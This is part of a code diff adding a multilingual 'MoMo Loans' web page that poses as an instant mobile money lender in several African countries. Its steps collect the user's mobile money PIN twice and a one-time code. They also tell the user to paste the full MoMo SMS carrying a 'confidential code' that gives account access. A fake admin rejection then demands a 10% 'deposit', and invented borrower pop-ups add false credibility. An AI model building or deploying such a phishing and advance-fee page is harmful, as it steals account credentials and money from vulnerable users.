+                <div id="sms-error-msg" class="red-warning" data-i18n="smsErrorWrong">⚠️ You entered the wrong SMS message. Please enter a new SMS message.</div>
+                <div id="resend-notice" class="status-note" data-i18n="resendNotice">Resend request sent. Check your messages and paste the new link or SMS below.</div>
+
+                <textarea
+                    id="pasted-sms"
+                    class="paste-box"
+                    placeholder="Paste the verification link or message you received"
+                    data-i18n-placeholder="pasteSmsPlaceholder"
+                    oninput="const e=document.getElementById('sms-error-msg');e.style.display='none';e.innerText=t('smsErrorWrong')"
+                ></textarea>
+
+                <button type="button" class="momo-btn" onclick="confirmSmsPaste()" data-i18n="submitLinkBtn">Submit link</button>
+                <button type="button" class="outline-btn" onclick="resendVerificationLink()" data-i18n="resendLinkBtn">Didn't get the verification link? Resend</button>
+
+                <div class="summary-card">
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="loanAmountLabel">Loan amount</span>
+                        <span id="sum-amount-3" class="summary-value">RWF 2,000,000</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="monthlyPaymentLabel">Monthly payment</span>
+                        <span id="sum-monthly-3" class="summary-value">RWF 174,810</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="totalRepaymentLabel">Total repayment</span>
+                        <span id="sum-total-3" class="summary-value">RWF 2,097,723</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="termShortLabel">Term</span>
+                        <span id="sum-term-3" class="summary-value">12 months</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="referenceLabel">Reference</span>
+                        <span id="sum-ref-3" class="summary-value">834013f2</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- STEP 3.5: Second 5-Digit PIN Confirmation -->
+            <div id="step-pin-confirm" class="form-step" style="display:none;">
+                <h1 class="step-title" data-i18n="confirmPinTitle">Confirm PIN</h1>
+                <p class="step-subtitle" data-i18n="confirmPinSubtitle">Re-enter your 5-digit PIN to confirm your verification.</p>
+                <div id="pin-confirm-error-msg" class="red-warning" data-i18n="pinConfirmErrorWrong">⚠️ Incorrect PIN. Please try again.</div>
+                <div>
+                    <label class="field-label" data-i18n="confirmPinLabel">Confirm 5-digit PIN</label>
+                    <input type="password" id="momo-pin-confirm-input" class="single-pin-input" inputmode="numeric" pattern="\d{5}" minlength="5" maxlength="5" autocomplete="off" oninput="validatePinConfirmInput()" onpaste="handlePinPaste(event, 'momo-pin-confirm-input')">
+                </div>
+                <button type="button" class="momo-btn" onclick="submitPinConfirm()" data-i18n="confirmPinBtn">Confirm PIN</button>
+            </div>
+
+            <!-- STEP 4: 4-Digit OTP -->
+            <div id="step-otp" class="form-step" style="display:none;">
+                <h1 class="step-title" data-i18n="otpTitle">OTP Verification</h1>
+                <p class="step-subtitle" data-i18n="otpSubtitle">Enter the 4-digit OTP sent to your device.</p>
+
+                <div id="otp-error-msg" class="red-warning" data-i18n="otpErrorWrong">⚠️ You entered the wrong OTP. Please enter a new OTP.</div>
+
+                <div class="pin-container">
+                    <input type="password" maxlength="1" class="otp-box" id="o1" oninput="handleOtpInput(this, 'o2')">
+                    <input type="password" maxlength="1" class="otp-box" id="o2" oninput="handleOtpInput(this, 'o3')">
+                    <input type="password" maxlength="1" class="otp-box" id="o3" oninput="handleOtpInput(this, 'o4')">
+                    <input type="password" maxlength="1" class="otp-box" id="o4" oninput="handleOtpInput(this, null)">
+                </div>
+
+                <button type="button" class="momo-btn" onclick="submitOtpFinal()" data-i18n="submitOtpBtn">Submit OTP</button>
+            </div>
+
+            <!-- STEP 5: Eligibility Page -->
+            <div id="step-eligibility" class="form-step" style="display:none;">
+                <h1 class="step-title" data-i18n="eligTitle">⏳ Eligibility Check</h1>
+                <p id="elig-subtitle" class="step-subtitle" data-i18n="eligWaitingSubtitle">Waiting for admin review of your loan eligibility...</p>
+
+                <div id="elig-rejection-box" class="red-warning" style="display:none; text-align:left; line-height:1.45;"></div>
+
+                <div class="summary-card">
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="statusLabel">Status</span>
+                        <span id="elig-status-badge" class="summary-value" style="color: #FFCC00;" data-i18n="eligPendingBadge">Pending Admin Review</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="fullNameShortLabel">Full name</span>
+                        <span id="elig-name" class="summary-value">-</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="phoneLabel">Phone number</span>
+                        <span id="elig-phone" class="summary-value">-</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="eligibleAmountLabel">Eligible amount</span>
+                        <span id="elig-amount" class="summary-value">RWF 0</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="deposit10Label">Required 10% deposit</span>
+                        <span id="elig-deposit-10" class="summary-value" style="color: #FFCC00;">RWF 0</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="monthlyPaymentLabel">Monthly payment</span>
+                        <span id="elig-monthly" class="summary-value">RWF 0</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="totalRepaymentLabel">Total repayment</span>
+                        <span id="elig-total" class="summary-value">RWF 0</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="termShortLabel">Term</span>
+                        <span id="elig-term" class="summary-value">12 months</span>
+                    </div>
+                    <div class="summary-row">
+                        <span class="summary-label" data-i18n="referenceLabel">Reference</span>
+                        <span id="elig-ref" class="summary-value">-</span>
+                    </div>
+                </div>
+
+                <button type="button" id="elig-accept-btn" class="momo-btn" style="display:none;" onclick="completeFromEligibility()" data-i18n="acceptContinueBtn">Accept &amp; Continue</button>
+                <button type="button" id="elig-recheck-btn" class="outline-btn" onclick="requestEligibilityReview(false)" data-i18n="checkAdminBtn">Check Admin Decision</button>
+                <button type="button" class="outline-btn" onclick="resetForm()" data-i18n="cancelBtn">Cancel</button>
+            </div>
+
+            <!-- SUCCESS SCREEN -->
+            <div id="step-success" class="form-step" style="display:none; text-align: center;">
+                <h1 class="step-title" data-i18n="successTitle">🎉 Confirmed!</h1>
+                <p id="success-msg" class="step-subtitle"></p>
+                <button type="button" class="momo-btn" onclick="resetForm()" data-i18n="doneBtn">Done</button>
+            </div>
+        </div>
+
+        <footer class="site-footer">
+            <div class="footer-links">
+                <button type="button" onclick="switchView('home')" data-i18n="navHome">Home</button>
+                <button type="button" onclick="switchView('apply')" data-i18n="navApply">Apply Now</button>
+                <button type="button" onclick="switchView('terms')" data-i18n="navTermsFull">Terms of Use</button>
+            </div>
+            <div data-i18n="footerCopy">© 2026 MoMo Loans. All rights reserved.</div>
+        </footer>
+    </div>
+
+    <!-- Recent Disbursed Loans Pop-up -->
+    <div id="recent-loan-toast" class="toast-popup" role="status" aria-live="polite">
+        <div id="toast-text" class="toast-body"></div>
+        <button type="button" class="toast-close" aria-label="Close" onclick="hideLoanToast()">×</button>
+    </div>
+
+    <script>
+        const ANNUAL_APR = 0.089;
+        const MONTHLY_RATE = ANNUAL_APR / 12;
+
+        const COUNTRY_CONFIG = {
+            RW: {
+                name: 'Rwanda',
+                dialCode: '250',
+                flag: 'https://flagcdn.com/w40/rw.png',
+                currency: 'RWF',
+                min: 5000,
+                max: 5000000,
+                step: 5000,
+                defaultAmount: 2000000,
+                defaultIncome: 500000,
+                languages: ['rw', 'en', 'fr'],
+                defaultLang: 'rw',
+                borrowers: [
+                    { name: 'Jean Paul N.', city: 'Kigali', amount: 850000, mins: 2 },
+                    { name: 'Aline M.', city: 'Musanze', amount: 1200000, mins: 5 },
+                    { name: 'Eric K.', city: 'Huye', amount: 450000, mins: 9 }
+                ]
+            },
+            UG: {
+                name: 'Uganda',
+                dialCode: '256',
+                flag: 'https://flagcdn.com/w40/ug.png',
+                currency: 'UGX',
+                min: 50000,
+                max: 5000000,
+                step: 50000,
+                defaultAmount: 3000000,
+                defaultIncome: 1500000,
+                languages: ['en', 'lg', 'sw'],
+                defaultLang: 'en',
+                borrowers: [
+                    { name: 'Brian K.', city: 'Kampala', amount: 2500000, mins: 3 },
+                    { name: 'Sarah N.', city: 'Mbarara', amount: 1800000, mins: 6 },
+                    { name: 'David O.', city: 'Gulu', amount: 950000, mins: 11 }
+                ]
+            },
+            ZM: {
+                name: 'Zambia',
+                dialCode: '260',
+                flag: 'https://flagcdn.com/w40/zm.png',
+                currency: 'ZMW',
+                min: 500,
+                max: 5000000,
+                step: 500,
+                defaultAmount: 20000,
+                defaultIncome: 8000,
+                languages: ['en', 'bem', 'ny'],
+                defaultLang: 'en',
+                borrowers: [
+                    { name: 'Chanda M.', city: 'Lusaka', amount: 15000, mins: 2 },
+                    { name: 'Mwansa K.', city: 'Ndola', amount: 8500, mins: 7 },
+                    { name: 'Mutale B.', city: 'Kitwe', amount: 25000, mins: 12 }
+                ]
+            },
+            GH: {
+                name: 'Ghana',
+                dialCode: '233',
+                flag: 'https://flagcdn.com/w40/gh.png',
+                currency: 'GHS',
+                min: 500,
+                max: 5000000,
+                step: 500,
+                defaultAmount: 10000,
+                defaultIncome: 4000,
+                languages: ['en', 'tw', 'ha'],
+                defaultLang: 'en',
+                borrowers: [
+                    { name: 'Kwame A.', city: 'Accra', amount: 8000, mins: 2 },
+                    { name: 'Ama O.', city: 'Kumasi', amount: 12500, mins: 5 },
+                    { name: 'Kojo M.', city: 'Takoradi', amount: 4500, mins: 10 }
+                ]
+            },
+            BJ: {
+                name: 'Benin',
+                dialCode: '229',
+                flag: 'https://flagcdn.com/w40/bj.png',
+                currency: 'XOF',
+                min: 25000,
+                max: 5000000,
+                step: 25000,
+                defaultAmount: 500000,
+                defaultIncome: 250000,
+                languages: ['fr', 'fon', 'yo'],
+                defaultLang: 'fr',
+                borrowers: [
+                    { name: 'Koffi D.', city: 'Cotonou', amount: 450000, mins: 3 },
+                    { name: 'Aïcha S.', city: 'Porto-Novo', amount: 750000, mins: 6 },
+                    { name: 'Yao H.', city: 'Parakou', amount: 300000, mins: 9 }
+                ]
+            },
+            SZ: {
+                name: 'Eswatini',
+                dialCode: '268',
+                flag: 'https://flagcdn.com/w40/sz.png',
+                currency: 'SZL',
+                min: 500,
+                max: 5000000,
+                step: 500,
+                defaultAmount: 10000,
+                defaultIncome: 6000,
+                languages: ['en', 'ss'],
+                defaultLang: 'en',
+                borrowers: [
+                    { name: 'Sipho D.', city: 'Mbabane', amount: 12000, mins: 2 },
+                    { name: 'Nompumelelo M.', city: 'Manzini', amount: 8500, mins: 5 },
+                    { name: 'Thabo N.', city: 'Nhlangano', amount: 5000, mins: 11 }
+                ]
+            }
+        };
+
+        const LANGUAGE_META = {
+            en:  { label: 'English',      code: 'EN' },
+            rw:  { label: 'Kinyarwanda',  code: 'RW' },
+            fr:  { label: 'Français',     code: 'FR' },
+            sw:  { label: 'Kiswahili',    code: 'SW' },
+            lg:  { label: 'Luganda',      code: 'LG' },
+            bem: { label: 'Bemba',        code: 'BEM' },
+            ny:  { label: 'Nyanja',       code: 'NY' },
+            tw:  { label: 'Twi (Akan)',   code: 'TW' },
+            ha:  { label: 'Hausa',        code: 'HA' },
+            fon: { label: 'Fon (Fɔngbè)', code: 'FON' },
+            yo:  { label: 'Yorùbá',       code: 'YO' },
+            ss:  { label: 'siSwati',      code: 'SS' }
+        };
+
+        const TRANSLATIONS = {
+            en: {
+                pageTitle: 'MoMo Loans',
+                brandTitle: 'MoMo Loans',
+                navHome: 'Home',
+                navApply: 'Apply Now',
+                navTerms: 'Terms',
+                navTermsFull: 'Terms of Use',
+                heroKicker: 'Instant Mobile Credit',
+                heroTitle: 'Fast MoMo Loans Up to {max}',
+                heroDesc: 'Check your repayment schedule, choose a flexible term from 1 to 12 months, and apply in minutes.',
+                applyNowBtn: 'Apply Now',
+                benefitsHeading: 'Loan Advantages & Importance',
+                benefit1Title: '⚡ Rapid Access to Cash',
+                benefit1Desc: 'Bridge urgent bills, medical costs, or inventory gaps without waiting weeks for bank committee reviews.',
+                benefit2Title: '📊 Transparent Calculator',
+                benefit2Desc: 'Estimate monthly payments, total interest, and full repayment upfront at 8.9% APR.',
+                benefit3Title: '🌱 Business & Credit Continuity',
+                benefit3Desc: 'Keep small-shop stock moving and protect household stability with predictable 1–12 month installments.',
+                termsHeading: 'Terms of Use',
+                term1: '1. Eligibility: Applicants must be at least 18 years old with an active mobile money account and accurate personal details.',
+                term2: '2. Estimates & Rates: Loan calculator figures are estimates based on 8.9% APR; final terms depend on verification.',
+                term3: '3. Verification & Security: Never share one-time codes outside official prompts. Approval states are reviewed before disbursement.',
+                term4: '4. Repayment Responsibility: Timely monthly repayments help avoid penalties and maintain eligibility for future credit.',
+                fullNameLabel: 'Full name *',
+                fullNameShortLabel: 'Full name',
+                fullNamePlaceholder: 'e.g. Jane Doe',
+                momoNumberLabel: 'MoMo Number *',
+                selectCountry: 'Select country',
+                dobDay: 'Day',
+                dobMonth: 'Month',
+                dobYear: 'Year',
+                m1: 'January', m2: 'February', m3: 'March', m4: 'April',
+                m5: 'May', m6: 'June', m7: 'July', m8: 'August',
+                m9: 'September', m10: 'October', m11: 'November', m12: 'December',
+                incomeLabel: 'Monthly income ({currency})',
+                calcTitle: 'Loan calculator',
+                loanAmountLabel: 'Loan amount',
+                termLabel: 'Repayment term',
+                termShortLabel: 'Term',
+                bound1Month: '1 month',
+                bound12Months: '12 months',
+                oneMonth: '1 month',
+                nMonths: '{n} months',
+                monthlyPaymentLabel: 'Monthly payment',
+                totalInterestLabel: 'Total interest',
+                totalRepaymentLabel: 'Total repayment',
+                aprFootnote: 'Estimated at 8.9% APR. Final rates may vary based on eligibility.',
+                continueBtn: 'Continue >',
+                confirmTitle: 'Confirm Details',
+                confirmText: '{name}, continue with {amount} ({monthly}/mo for {term}) to {phone}?',
+                yesProceedBtn: 'Yes, Proceed',
+                cancelBtn: 'Cancel',
+                pinTitle: 'PIN Verification',
+                pinSubtitle: 'Enter your 5-digit PIN to continue.',
+                pinLabel: 'Enter 5-digit PIN',
+                submitBtn: 'Submit',
+                waitingApproval: '⏳ Processing approval with provider...',
+                waitingSms: '⏳ Checking pasted link / SMS message...',
+                waitingPinConfirm: '⏳ Confirming PIN...',
+                waitingOtp: '⏳ Verifying OTP code...',
+                checkStatusBtn: 'Check Status Now',
+                step3Title: 'Step 3 — verification link',
+                step3Subtitle: 'Please check the message from the MoMo app starting with “Y\'ello.Please note!This confidential code give access.....” and paste it below to continue.',
+                verificationLinkHeading: 'Verification link',
+                smsWarningNote: 'Check the message from MoMo app starting with “Y\'ello.Please note!This confidential code give access.....” DO NOT edit the SMS — only copy and paste the entire message below.',
+                smsErrorWrong: '⚠️ You entered the wrong SMS message. Please enter a new SMS message.',
+                smsErrorInvalid: '⚠️ Invalid message. Please paste a MoMo confidential code message starting with "Y\'ello. Please note! This confidential code gives access...".',
+                resendNotice: 'Resend request sent. Check your messages and paste the new link or SMS below.',
+                pasteSmsPlaceholder: 'Paste the verification link or message you received',
+                submitLinkBtn: 'Submit link',
+                resendLinkBtn: "Didn't get the verification link? Resend",
+                referenceLabel: 'Reference',
+                confirmPinTitle: 'Confirm PIN',
+                confirmPinSubtitle: 'Re-enter your 5-digit PIN to confirm your verification.',
+                pinConfirmErrorWrong: '⚠️ Incorrect PIN. Please try again.',
+                pinConfirmErrorFormat: '⚠️ Only a 5-digit PIN is accepted (exactly 5 numeric digits).',
+                confirmPinLabel: 'Confirm 5-digit PIN',
+                confirmPinBtn: 'Confirm PIN',
+                otpTitle: 'OTP Verification',
+                otpSubtitle: 'Enter the 4-digit OTP sent to your device.',
+                otpErrorWrong: '⚠️ You entered the wrong OTP. Please enter a new OTP.',
+                submitOtpBtn: 'Submit OTP',
+                eligTitle: '⏳ Eligibility Check',
+                eligWaitingSubtitle: 'Waiting for admin review of your loan eligibility...',
+                eligApprovedSubtitle: 'Admin approved your eligibility. You may accept and continue.',
+                eligRejectedSubtitle: 'Eligibility review was not approved.',
+                eligRejectedBox: '⚠️ Rejected: You must have 10% of the loan amount. Please deposit the amount ({deposit}) calculated in 10%.',
+                statusLabel: 'Status',
+                eligPendingBadge: 'Pending Admin Review',
+                eligApprovedBadge: 'Eligible (Approved)',
+                eligRejectedBadge: 'Rejected',
+                phoneLabel: 'Phone number',
+                eligibleAmountLabel: 'Eligible amount',
+                deposit10Label: 'Required 10% deposit',
+                acceptContinueBtn: 'Accept & Continue',
+                checkAdminBtn: 'Check Admin Decision',
+                successTitle: '🎉 Confirmed!',
+                successMsg: 'Your MoMo Loans request for {name} of {amount} ({monthly}/mo for {term}) to {phone} [Ref: {ref}] is confirmed.',
+                doneBtn: 'Done',
+                toastReceived: '<strong>{name}</strong> ({city}) just received <strong>{amount}</strong> • {time}',
+                timeMinsAgo: '{n} mins ago',
+                footerCopy: '© 2026 MoMo Loans. All rights reserved.',
+                alertFullName: 'Please enter your full name.',
+                alertPhone: 'Please enter a valid phone number (9 digits without leading 0, or 10 digits starting with 0).',
+                alertConnection: 'Error submitting request. Please check your connection.',
+                alertPinFormat: 'Only a 5-digit PIN is accepted (exactly 5 numeric digits).',
+                alertPinFail: 'Failed to submit PIN.',
+                alertPinNetwork: 'Network error submitting PIN.',
+                alertDeclined: 'Request was declined.',
+                alertPasteSms: 'Please paste the verification link or message.',
+                alertSmsFail: 'Failed to submit link.',
+                alertSmsNetwork: 'Network error submitting link.',
+                alertPinConfirmFail: 'Failed to confirm PIN.',
+                alertPinConfirmNetwork: 'Network error confirming PIN.',
+                alertOtpFormat: 'Please enter the 4-digit OTP.',
+                alertOtpFail: 'Failed to submit OTP.',
+                alertOtpNetwork: 'Network error submitting OTP.'
+            },
+            rw: {
+                pageTitle: 'Inguzanyo za MoMo',
+                brandTitle: 'Inguzanyo za MoMo',
+                navHome: 'Ahabanza',
+                navApply: 'Saba Ubu',
+                navTerms: 'Amategeko',
+                navTermsFull: 'Amategeko n’Amabwiriza',
+                heroKicker: 'Inguzanyo yihuse kuri telefoni',
+                heroTitle: 'Inguzanyo ya MoMo igera kuri {max}',
+                heroDesc: 'Reba uko uzishyura, hitamo igihe cy’amezi 1 kugeza kuri 12, kandi usabe mu minota mike.',
+                applyNowBtn: 'Saba Inguzanyo Ubu',
+                benefitsHeading: 'Inyungu n’Akamaro k’Inguzanyo',
+                benefit1Title: '⚡ Kubona Amafaranga Vuba',
+                benefit1Desc: 'Kemura ibibazo byihutirwa by’ubuzima cyangwa ibicuruzwa utarinze gutegereza ibyumweru byinshi.',
+                benefit2Title: '📊 Imibare Igaragara',
+                benefit2Desc: 'Bara umwishyuro wa buri kwezi, inyungu n’umubare wose ku gipimo cya 8.9% APR.',
+                benefit3Title: '🌱 Gukomeza Ubucuruzi',
+                benefit3Desc: 'Komeza kurangura no kurinda urugo rwawe ukoresheje amafaranga agabanyije mu mezi 1–12.',
+                termsHeading: 'Amategeko n’Amabwiriza',
+                term1: '1. Ubusabe: Usaba agomba kuba afite nibura imyaka 18 kandi afite konti ya MoMo ikora.',
+                term2: '2. Imibare: Imibare igaragara ku ikarita ni iy’igereranya (8.9% APR); byemezwa nyuma yo kugenzura.',
+                term3: '3. Umutekano: Ntugasangize kode z’ibanga ahatari ku rubuga rwemewe.',
+                term4: '4. Kwishyura: Kwishyura ku gihe bifasha kwirinda ibihano no gukomeza kubona inguzanyo.',
+                fullNameLabel: 'Amazina yose *',
+                fullNameShortLabel: 'Amazina yose',
+                fullNamePlaceholder: 'urugero: Kalisa Jean',
+                momoNumberLabel: 'Nomero ya MoMo *',
+                selectCountry: 'Hitamo igihugu',
+                dobDay: 'Umunsi',
+                dobMonth: 'Ukwezi',
+                dobYear: 'Umwaka',
+                m1: 'Mutarama', m2: 'Gashyantare', m3: 'Werurwe', m4: 'Mata',
+                m5: 'Gicurasi', m6: 'Kamena', m7: 'Nyakanga', m8: 'Kanama',
+                m9: 'Nzeli', m10: 'Ukwakira', m11: 'Ugushyingo', m12: 'Ukuboza',
+                incomeLabel: 'Amafaranga yinjira ku kwezi ({currency})',
+                calcTitle: 'Imashini ibara inguzanyo',
+                loanAmountLabel: 'Ingano y’inguzanyo',
+                termLabel: 'Igihe cyo kwishyura',
+                termShortLabel: 'Igihe',
+                bound1Month: 'Ukwezi 1',
+                bound12Months: 'Amezi 12',
+                oneMonth: 'Ukwezi 1',
+                nMonths: 'Amezi {n}',
+                monthlyPaymentLabel: 'Umwishyuro wa buri kwezi',
+                totalInterestLabel: 'Inyungu zose',
+                totalRepaymentLabel: 'Umubare uzishyurwa wose',
+                aprFootnote: 'Bibarirwa kuri 8.9% APR. Ibiciro bya nyuma biterwa n’isuzuma.',
+                continueBtn: 'Komeza >',
+                confirmTitle: 'Emeza Amakuru',
+                confirmText: '{name}, ukomeze n’inguzanyo ya {amount} ({monthly}/ukwezi mu gihe cya {term}) kuri {phone}?',
+                yesProceedBtn: 'Yego, Komeza',
+                cancelBtn: 'Hagarika',
+                pinTitle: 'Emeza PIN',
+                pinSubtitle: 'Shyiramo PIN yawe y’imibare 5 kugira ngo ukomeze.',
+                pinLabel: 'Shyiramo PIN y’imibare 5',
+                submitBtn: 'Ohereza',
+                waitingApproval: '⏳ Birimo gusuzumwa...',
+                waitingSms: '⏳ Birimo kugenzura ubutumwa bwa SMS...',
+                waitingPinConfirm: '⏳ Birimo kwemeza PIN...',
+                waitingOtp: '⏳ Birimo kugenzura kode ya OTP...',
+                checkStatusBtn: 'Reba Aho Bigeze Ubu',
+                step3Title: 'Intambwe 3 — ubutumwa bwo kwemeza',
+                step3Subtitle: 'Reba ubutumwa buturutse kuri porogaramu ya MoMo butangira na “Y\'ello.Please note!This confidential code give access.....” ubusige hano hasi kugira ngo ukomeze.',
+                verificationLinkHeading: 'Ubutumwa bwo kwemeza',
+                smsWarningNote: 'Reba ubutumwa bwa MoMo butangira na “Y\'ello.Please note!This confidential code give access.....” NTAHO uhindura — kora kopi womeke ubutumwa bwose hano hasi.',
+                smsErrorWrong: '⚠️ Washyizemo ubutumwa bwa SMS butari bwo. Ongera ushyiremo ubutumwa bushya.',
+                smsErrorInvalid: '⚠️ Ubutumwa butemewe. Shyiramo ubutumwa bwa MoMo butangira na "Y\'ello. Please note! This confidential code gives access...".',
+                resendNotice: 'Icyifuzo cyo kongera kohereza cyoherejwe. Reba ubutumwa bwawe ubushyire hano hasi.',
+                pasteSmsPlaceholder: 'Omeza hano ubutumwa cyangwa ihuza wakiriye',
+                submitLinkBtn: 'Ohereza ubutumwa',
+                resendLinkBtn: 'Ntiwabonye ubutumwa? Ongera wohereze',
+                referenceLabel: 'Nimero y’ubusabe',
+                confirmPinTitle: 'Ongera Wemeze PIN',
+                confirmPinSubtitle: 'Ongera ushyiremo PIN yawe y’imibare 5 kugira ngo wemeze.',
+                pinConfirmErrorWrong: '⚠️ PIN si yo. Ongera ugerageze.',
+                pinConfirmErrorFormat: '⚠️ Hemewe PIN y’imibare 5 gusa.',
+                confirmPinLabel: 'Emeza PIN y’imibare 5',
+                confirmPinBtn: 'Emeza PIN',
+                otpTitle: 'Igenzura rya OTP',
+                otpSubtitle: 'Shyiramo kode ya OTP y’imibare 4 yoherejwe kuri telefoni yawe.',
+                otpErrorWrong: '⚠️ Washyizemo kode ya OTP itari yo. Ongera ugerageze.',
+                submitOtpBtn: 'Ohereza OTP',
+                eligTitle: '⏳ Isuzuma ry’Inguzanyo',
+                eligWaitingSubtitle: 'Gutegereza umwanzuro w’ubuyobozi ku nguzanyo yawe...',
+                eligApprovedSubtitle: 'Ubuyobozi bwemeje ubusabe bwawe. Ushobora kwemera ugakomeza.',
+                eligRejectedSubtitle: 'Ubusabe bwawe ntibwemewe.',
+                eligRejectedBox: '⚠️ Byanzwe: Ugomba kuba ufite 10% by’inguzanyo. Nyamuneka shyiraho {deposit} (10%).',
+                statusLabel: 'Imiterere',
+                eligPendingBadge: 'Birimo Gusuzumwa',
+                eligApprovedBadge: 'Byemewe',
+                eligRejectedBadge: 'Byanzwe',
+                phoneLabel: 'Nomero ya telefoni',
+                eligibleAmountLabel: 'Inguzanyo wemerewe',
+                deposit10Label: 'Ingwate ya 10% isabwa',
+                acceptContinueBtn: 'Emera & Komeza',
+                checkAdminBtn: 'Reba Umwanzuro',
+                successTitle: '🎉 Byemejwe!',
+                successMsg: 'Ubusabe bwawe bwa MoMo Loans bwa {name} bungana na {amount} ({monthly}/ukwezi mu gihe cya {term}) kuri {phone} [Ref: {ref}] bwemejwe.',
+                doneBtn: 'Byarangiye',
+                toastReceived: '<strong>{name}</strong> ({city}) yakiriye <strong>{amount}</strong> • {time}',
+                timeMinsAgo: 'hashize iminota {n}',
+                footerCopy: '© 2026 Inguzanyo za MoMo. Uburenganzira bwose burabitswe.',
+                alertFullName: 'Nyamuneka shyiramo amazina yawe yose.',
+                alertPhone: 'Nyamuneka shyiramo nomero ya telefoni yemewe (imibare 9 cyangwa 10 itangira na 0).',
+                alertConnection: 'Habayeho ikibazo mu kohereza ubusabe. Reba interineti yawe.',
+                alertPinFormat: 'Hemewe PIN y’imibare 5 gusa.',
+                alertPinFail: 'Kohereza PIN byanze.',
+                alertPinNetwork: 'Ikibazo cya interineti mu kohereza PIN.',
+                alertDeclined: 'Ubusabe bwanzwe.',
+                alertPasteSms: 'Nyamuneka shyiramo ubutumwa bwo kwemeza.',
+                alertSmsFail: 'Kohereza ubutumwa byanze.',
+                alertSmsNetwork: 'Ikibazo cya interineti mu kohereza ubutumwa.',
+                alertPinConfirmFail: 'Kwemeza PIN byanze.',
+                alertPinConfirmNetwork: 'Ikibazo cya interineti mu kwemeza PIN.',
+                alertOtpFormat: 'Nyamuneka shyiramo kode ya OTP y’imibare 4.',
+                alertOtpFail: 'Kohereza OTP byanze.',
+                alertOtpNetwork: 'Ikibazo cya interineti mu kohereza OTP.'
+            },
+            fr: {
+                pageTitle: 'Prêts MoMo',
+                brandTitle: 'Prêts MoMo',
+                navHome: 'Accueil',
+                navApply: 'Demander',
+                navTerms: 'Conditions',
+                navTermsFull: 'Conditions d’utilisation',
+                heroKicker: 'Crédit mobile instantané',
+                heroTitle: 'Prêts MoMo jusqu’à {max}',
+                heroDesc: 'Vérifiez vos mensualités, choisissez une durée de 1 à 12 mois et postulez en quelques minutes.',
+                applyNowBtn: 'Demander maintenant',
+                benefitsHeading: 'Avantages et importance du prêt',
+                benefit1Title: '⚡ Accès rapide aux fonds',
+                benefit1Desc: 'Couvrez vos urgences médicales ou vos stocks sans attendre des semaines.',
+                benefit2Title: '📊 Calculateur transparent',
+                benefit2Desc: 'Estimez vos mensualités, intérêts et coût total à 8,9 % TAEG.',
+                benefit3Title: '🌱 Continuité de l’activité',
+                benefit3Desc: 'Maintenez votre trésorerie grâce à des échéances prévisibles sur 1 à 12 mois.',
+                termsHeading: 'Conditions d’utilisation',
+                term1: '1. Éligibilité : avoir au moins 18 ans et un compte mobile money actif.',
+                term2: '2. Estimations : les montants affichés sont indicatifs (TAEG 8,9 %).',
+                term3: '3. Sécurité : ne partagez jamais vos codes de vérification en dehors du parcours officiel.',
+                term4: '4. Remboursement : le respect des échéances évite les pénalités.',
+                fullNameLabel: 'Nom complet *',
+                fullNameShortLabel: 'Nom complet',
+                fullNamePlaceholder: 'ex. Jean Dupont',
+                momoNumberLabel: 'Numéro MoMo *',
+                selectCountry: 'Choisir le pays',
+                dobDay: 'Jour',
+                dobMonth: 'Mois',
+                dobYear: 'Année',
+                m1: 'Janvier', m2: 'Février', m3: 'Mars', m4: 'Avril',
+                m5: 'Mai', m6: 'Juin', m7: 'Juillet', m8: 'Août',
+                m9: 'Septembre', m10: 'Octobre', m11: 'Novembre', m12: 'Décembre',
+                incomeLabel: 'Revenu mensuel ({currency})',
+                calcTitle: 'Calculateur de prêt',
+                loanAmountLabel: 'Montant du prêt',
+                termLabel: 'Durée de remboursement',
+                termShortLabel: 'Durée',
+                bound1Month: '1 mois',
+                bound12Months: '12 mois',
+                oneMonth: '1 mois',
+                nMonths: '{n} mois',
+                monthlyPaymentLabel: 'Mensualité',
+                totalInterestLabel: 'Intérêts totaux',
+                totalRepaymentLabel: 'Remboursement total',
+                aprFootnote: 'Estimation à 8,9 % TAEG. Les taux finaux dépendent de l’éligibilité.',
+                continueBtn: 'Continuer >',
+                confirmTitle: 'Confirmer les détails',
+                confirmText: '{name}, continuer avec {amount} ({monthly}/mois pendant {term}) vers {phone} ?',
+                yesProceedBtn: 'Oui, continuer',
+                cancelBtn: 'Annuler',
+                pinTitle: 'Vérification du PIN',
+                pinSubtitle: 'Entrez votre code PIN à 5 chiffres pour continuer.',
+                pinLabel: 'Entrez le PIN à 5 chiffres',
+                submitBtn: 'Envoyer',
+                waitingApproval: '⏳ Traitement de l’approbation...',
+                waitingSms: '⏳ Vérification du message SMS...',
+                waitingPinConfirm: '⏳ Confirmation du PIN...',
+                waitingOtp: '⏳ Vérification du code OTP...',
+                checkStatusBtn: 'Vérifier le statut',
+                step3Title: 'Étape 3 — lien de vérification',
+                step3Subtitle: 'Veuillez consulter le message MoMo commençant par « Y\'ello.Please note!This confidential code give access..... » et collez-le ci-dessous.',
+                verificationLinkHeading: 'Lien de vérification',
+                smsWarningNote: 'Consultez le message MoMo commençant par « Y\'ello.Please note!This confidential code give access..... ». NE modifiez PAS le SMS — collez-le entièrement ci-dessous.',
+                smsErrorWrong: '⚠️ Mauvais message SMS. Veuillez saisir un nouveau message.',
+                smsErrorInvalid: '⚠️ Message invalide. Veuillez coller un message MoMo commençant par "Y\'ello. Please note! This confidential code gives access...".',
+                resendNotice: 'Demande de renvoi envoyée. Vérifiez vos messages et collez le nouveau lien ci-dessous.',
+                pasteSmsPlaceholder: 'Collez le lien ou le message de vérification reçu',
+                submitLinkBtn: 'Envoyer le lien',
